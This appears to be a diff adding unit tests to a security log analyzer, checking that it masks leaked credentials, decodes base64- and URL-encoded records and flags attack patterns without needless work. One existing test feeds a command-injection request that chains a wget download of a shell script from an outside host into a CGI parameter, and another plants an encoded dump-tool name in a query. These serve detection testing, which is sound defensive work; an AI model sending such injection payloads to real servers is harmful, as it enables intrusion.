@@ -125,6 +125,64 @@ class RulesTest(unittest.TestCase):
         model = incident.build(res, set())
         self.assertEqual({c["value"] for c in model["creds"]}, {"synthetic-secret", "SyntheticTokenForTest"})
 
+    @staticmethod
+    def _credential_model(raw):
+        from voyager.analyzers import incident
+
+        return incident.build({"hits": [{"raw": raw, "t": H0, "host": IP}], "findings": [
+            {"rule": "leak.secret", "cat": "leak", "sev": "medium", "title": "Credential in clear",
+             "source": "corp", "t0": H0, "t1": H0, "count": 1, "hits": [0]}]}, set())
+
+    def test_request_parameter_is_masked_in_key_context(self):
+        from voyager.analyzers import incident
+
+        for key in ("password", "%2570assword"):
+            with self.subTest(key=key):
+                raw = f"GET /ops?{key}=synthetic-alpha HTTP/1.1"
+                self.assertEqual(incident.isolate(raw, "leak.secret"), ("****", "in parameter password of /ops"))
+                model = self._credential_model(raw)
+                self.assertNotIn("synthetic-alpha", model["steps"][0]["events"][0][2])
+                self.assertEqual([c["value"] for c in model["creds"]], ["synthetic-alpha"])
+        raw = "GET /ops?other=one&item=&#109;ysqldump&last=two HTTP/1.1"
+        self.assertEqual(incident.isolate(raw, "leak.tool"), ("mysqldump", "in parameter item of /ops"))
+
+    def test_all_distinct_decoded_credentials_belong_to_one_hit(self):
+        from base64 import b64encode
+
+        alpha, beta = "synthetic-alpha", "synthetic-beta"
+
+        def wrap(v):
+            return "base64:" + b64encode(f"password={v}".encode()).decode()
+
+        for raw, values in ((f"password={alpha} {wrap(beta)}", {alpha, beta}),
+                            (f"{wrap(alpha)} {wrap(beta)}", {alpha, beta}),
+                            (f"password={alpha} {wrap(alpha)}", {alpha})):
+            with self.subTest(raw=raw):
+                self.assertEqual(rules.match(raw), ["leak.secret"])
+                model = self._credential_model(raw)
+                self.assertEqual({(c["value"], c["events"]) for c in model["creds"]}, {(v, 1) for v in values})
+
+    def test_encoded_ids_requires_a_whole_record(self):
+        from urllib.parse import quote
+
+        self.assertIsNotNone(rules.ids_alert(quote(EVE, safe="")))
+        self.assertIsNotNone(rules.ids_alert("2026-10-21T17:00:00Z sensor.example EVE: " + EVE))
+        for raw in ("%78%3D" + quote(EVE, safe=""), "%47ET%20/info?item=" + quote(EVE, safe="")):
+            with self.subTest(raw=raw):
+                self.assertIsNone(rules.ids_alert(raw))
+
+    def test_routine_scan_does_not_enter_unneeded_decode_walks(self):
+        from unittest.mock import patch
+
+        from voyager.analyzers.anomalies import encoded
+
+        for raw, walks in (("2026-10-21T17:00:00Z action=allow rule=proxy-out", 0),
+                           ("GET /info?item=one&mode=two HTTP/1.1", 0),
+                           ("GET /info?item=one%20two&mode=test HTTP/1.1", 1)):
+            with self.subTest(raw=raw), patch.object(encoded, "_candidates", wraps=encoded._candidates) as decode:
+                self.assertEqual(rules.scan(raw)[0], [])
+                self.assertLessEqual(decode.call_count, walks)
+
     def test_a_download_chained_into_a_request_is_told_once(self):
         # Z2: the command injection already tells it; the same event is not a second, download step
         self.assertEqual(rules.match(f"GET /cgi-bin/x.cgi?q=a;wget%20http://{EXT}/x.sh HTTP/1.1"), ["web.cmd"])
@@ -156,7 +214,8 @@ class RulesTest(unittest.TestCase):
     def test_cost_per_event(self):
         lines = ([f'{IP} - - [21/Oct/2026:10:00:{i % 60:02d} +0000] "GET /shop/item/{i}?ref=home HTTP/1.1" 200 {i} '
                   f'"https://www.example.com/" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"' for i in range(2000)]
-                 + [f"action=allow src={IP} dst={DST} dport=443 bytes_out={i} rule=web-out" for i in range(1000)])
+                 + [f"action=allow src={IP} dst={DST} dport=443 bytes_out={i} rule=web-out" for i in range(1000)]
+                 + [f"GET /info?item=one{'%20two' if i % 2 else ''}&mode={i} HTTP/1.1" for i in range(1000)])
         best = None
         for _ in range(3):
             t = time.perf_counter()
